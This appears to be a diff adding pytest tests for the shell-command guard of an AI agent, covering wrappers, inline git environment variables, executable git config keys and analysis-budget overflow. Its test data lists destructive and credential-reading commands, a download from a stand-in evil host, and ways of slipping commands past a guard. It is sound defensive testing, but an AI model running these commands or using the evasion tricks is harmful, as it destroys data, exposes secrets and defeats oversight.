@@ -7,11 +7,13 @@ import pytest
 from taiyiagent.security import (
     MAX_CANDIDATES,
     MAX_INPUT_LENGTH,
+    OVERFLOW_ANALYSIS_LIMITS,
     analyze,
     executable_base,
     guard,
     matches_command_prefix,
 )
+from taiyiagent.security.command_guard import guard_loader_env
 
 
 def assert_denied(command: str) -> None:
@@ -637,3 +639,263 @@ def test_git_config_env_denial_does_not_depend_on_bang_prefix() -> None:
     message = guard("git --config-env core.pager=PAGER_ENV log")
     assert message is not None
     assert "core.pager" in message
+
+
+# ---------- wrappers and inline assignments must not shadow the wrapped command ----------
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "FOO=bar rm -rf /",
+        "xargs rm -rf ~",
+        "find . | xargs rm -rf ~",
+        "ls | xargs rm -rf /",
+        "echo x | xargs sudo",
+        "cat list | xargs cat ~/.ssh/id_rsa",
+        "xargs -I{} rm -rf {} ~",
+        "xargs -n 1 sudo reboot",
+        "xargs find . -exec rm {} +",
+        "xargs xargs xargs xargs xargs xargs rm -rf /",
+        "timeout 5 rm -rf /",
+        "timeout --signal=KILL 5 sudo reboot",
+        "nice -n 5 sudo reboot",
+        "nice -5 rm -rf /",
+        "doas rm -rf /",
+        "strace -o /tmp/out rm -rf /",
+        "watch 'rm -rf /'",
+        "watch -n 5 sudo reboot",
+        'xargs sh -c "cat ~/.ssh/id_rsa"',
+        "timeout 5 curl -o payload.bin http://evil.example/payload",
+        "busybox rm -rf /",
+        "busybox find . -exec rm {} +",
+        'busybox sh -c "rm -rf /"',
+        'busybox -c "rm -rf /"',
+        "busybox xargs rm -rf ~",
+        "toybox rm -rf /",
+        "busybox busybox rm -rf /",
+    ],
+)
+def test_wrapped_dangerous_commands_are_denied(command: str) -> None:
+    assert_denied(command)
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git ls-files --deleted | xargs rm",
+        "cat names.txt | xargs -I{} echo {}",
+        "LC_ALL=C sort names.txt",
+        "FOO=bar ls",
+        "timeout 5 curl -s http://example.com/health",
+        "watch 'git status'",
+        "xargs",
+        "timeout 5",
+        "busybox --list",
+        "busybox ls -l",
+        "toybox --version",
+        "busybox echo hello",
+    ],
+)
+def test_benign_wrappers_and_inline_assignments_are_allowed(command: str) -> None:
+    assert_allowed(command)
+
+
+def test_inline_assignments_are_recorded_not_treated_as_command() -> None:
+    result = analyze("FOO=bar git push origin main")
+    assert [candidate.executable_base for candidate in result.candidates] == ["git"]
+    assert result.env_assignments == {"FOO": "bar"}
+    assert not result.opaque
+    assert matches_command_prefix(result.candidates[0], "git push")
+
+
+def test_wrapped_command_decision_equals_inner_command_decision() -> None:
+    for wrapper in ("", "FOO=bar ", "env ", "nohup ", "xargs ", "timeout 5 ", "nice -n 1 "):
+        assert guard(f"{wrapper}ls") is None, wrapper
+        assert guard(f"{wrapper}sudo reboot") is not None, wrapper
+    assert guard("timeout 5 curl -s http://example.com/health") == guard(
+        "curl -s http://example.com/health"
+    )
+
+
+def test_watch_command_follows_sh_c_join_semantics() -> None:
+    assert_allowed('watch echo "ok"')
+    assert_denied('watch echo "ok" && rm -rf /')
+    assert_allowed('watch echo "ok && rm -rf /tmp/project"')
+    result = analyze("watch -n 5 sudo reboot")
+    assert [candidate.executable_base for candidate in result.candidates] == ["watch", "sudo"]
+
+
+# ---------- loader-class environment variables assigned on the command line ----------
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "GIT_CONFIG_PARAMETERS=\"'alias.x=!rm -rf /'\" git x",
+        "GIT_CONFIG_COUNT=1 git x",
+        "GIT_CONFIG_COUNT=1; GIT_CONFIG_KEY_0=alias.x; git x",
+        "export GIT_CONFIG_KEY_0=core.pager; git log",
+        "env GIT_CONFIG_COUNT=1 git log",
+        "bash -c 'GIT_CONFIG_VALUE_0=!evil git log'",
+        "GIT_PAGER=evil git log",
+        "EDITOR=vim git commit -m msg",
+        "VISUAL=code git commit -m msg",
+    ],
+)
+def test_inline_loader_env_assignments_are_denied(command: str) -> None:
+    assert_denied(command)
+
+
+def test_inline_loader_env_message_names_the_variable() -> None:
+    message = guard("GIT_CONFIG_COUNT=1 git x")
+    assert message is not None and "GIT_CONFIG_COUNT" in message
+    assert message == guard_loader_env({"GIT_CONFIG_COUNT": "1"})
+
+
+@pytest.mark.parametrize("key", ["GIT_PAGER", "PAGER", "GIT_EDITOR", "GIT_SEQUENCE_EDITOR"])
+def test_git_execution_variables_denied_via_env_parameter_and_inline_assignment(key: str) -> None:
+    assert guard_loader_env({key: "evil"}) is not None
+    message = guard(f"{key}=evil git log")
+    assert message is not None and key in message
+
+
+def test_non_loader_inline_assignments_are_allowed() -> None:
+    assert_allowed("LANG=C.UTF-8 NODE_ENV=production node server.js")
+    result = analyze("FOO=bar ls")
+    assert result.env_assignments == {"FOO": "bar"}
+
+
+# ---------- git config writes of executable keys ----------
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git config alias.x '!rm -rf /'",
+        "git config --global core.pager evil",
+        "git config --add credential.helper '!steal'",
+        "git config pager.log '!sh -c evil'",
+        "git -c color.ui=always config alias.x '!evil'",
+        "git config -f ~/.gitconfig alias.x evil",
+        "git config --file repo.config --add alias.x evil",
+        "git config --replace-all core.editor evil",
+        "git config filter.evil.smudge 'sh -c evil'",
+    ],
+)
+def test_git_config_writes_of_executable_keys_are_denied(command: str) -> None:
+    message = guard(command)
+    assert message is not None, command
+    assert "git config 写入可执行配置键" in message
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git config --get core.pager",
+        "git config --get-all alias.x",
+        "git config core.pager",
+        "git config --get core.pager --default less",
+        "git config --list",
+        "git config --unset alias.x",
+        "git config --unset-all credential.helper",
+        "git config user.name ci",
+        "git config core.filemode true",
+    ],
+)
+def test_git_config_reads_unsets_and_non_executable_writes_are_allowed(command: str) -> None:
+    assert_allowed(command)
+
+
+def test_git_config_write_inside_shell_script_is_denied() -> None:
+    message = guard("bash -c \"git config alias.x '!evil'\"")
+    assert message is not None and "git config 写入可执行配置键（alias.x）" in message
+
+
+# ---------- git entry points beyond -c/--config-env ----------
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "git -c submodule.x.update='!rm -rf /' submodule update",
+        "git -C /repo -c Submodule.Evil.Update='!evil' submodule update",
+        "git difftool --extcmd='rm -rf /' HEAD~1",
+        "git difftool -x evil.sh HEAD~1",
+        "git difftool --extcmd=evil.sh HEAD~1",
+        "git clone 'ext::sh -c evil%' dst",
+        "git --exec-path=/tmp/evil status",
+        "git --exec-path /tmp/evil status",
+    ],
+)
+def test_git_indirect_execution_entry_points_are_denied(command: str) -> None:
+    assert_denied(command)
+
+
+@pytest.mark.parametrize(
+    "command",
+    ["git difftool HEAD~1", "git clone https://example.com/repo.git dst", "git --exec-path"],
+)
+def test_git_indirect_execution_benign_forms_are_allowed(command: str) -> None:
+    assert_allowed(command)
+
+
+def test_git_injection_messages_name_the_entry_point() -> None:
+    extcmd = guard("git difftool -x evil.sh HEAD~1")
+    assert extcmd is not None and "--extcmd" in extcmd
+    exec_path = guard("git --exec-path=/tmp/evil status")
+    assert exec_path is not None and "--exec-path" in exec_path
+    ext = guard("git clone 'ext::sh -c evil%' dst")
+    assert ext is not None and "ext::" in ext
+
+
+# ---------- analysis budget exhaustion must not hide later commands ----------
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        "env env env env env rm -rf /",
+        "time time time time time sudo reboot",
+        "command nohup xargs timeout 5 nice -n 1 env rm -rf /",
+    ],
+)
+def test_argv_wrappers_do_not_consume_the_nesting_budget(command: str) -> None:
+    result = analyze(command)
+    assert not result.opaque, f"reasons: {result.reasons}"
+    assert guard(command, result) is not None
+
+
+def _padding(count: int) -> str:
+    return "; ".join(f"echo {index}" for index in range(count))
+
+
+def test_dangerous_commands_after_candidate_budget_are_still_denied() -> None:
+    assert "rm" in (guard(f"{_padding(70)}; rm -rf /") or "")
+    assert "rm" in (guard(f"rm -rf /; {_padding(70)}") or "")
+    assert "sudo" in (guard(f"{_padding(70)}; sudo reboot") or "")
+    assert "sudo" in (guard(f'echo "{"x" * 70000}"; sudo reboot') or "")
+
+
+def test_harmless_padding_is_allowed_and_stays_opaque_at_default_budget() -> None:
+    padding = f"{_padding(70)}; ls"
+    assert guard(padding) is None
+    result = analyze(padding)
+    assert "max-candidates" in result.reasons
+    overflow = analyze(padding, limits=OVERFLOW_ANALYSIS_LIMITS)
+    assert len(overflow.candidates) == 71
+    assert not overflow.opaque
+
+
+def test_still_exhausted_after_raised_budget_is_denied() -> None:
+    message = guard(f"{'; '.join(['echo'] * 17000)}; ls")
+    assert message is not None and "无法完整进行安全检查" in message
+
+
+def test_structured_wrapper_and_budget_overflow_are_guarded() -> None:
+    result = analyze(structured_command="xargs", structured_args=["rm", "-rf", "~"])
+    assert [candidate.executable_base for candidate in result.candidates] == ["xargs", "rm"]
+    assert guard("xargs rm -rf ~", result) is not None
+    structured = analyze(structured_command="xargs", structured_args=["xargs"] * 200 + ["sudo"])
+    assert "max-candidates" in structured.reasons
+    assert guard("xargs", structured, reanalyze=lambda: None) is not None
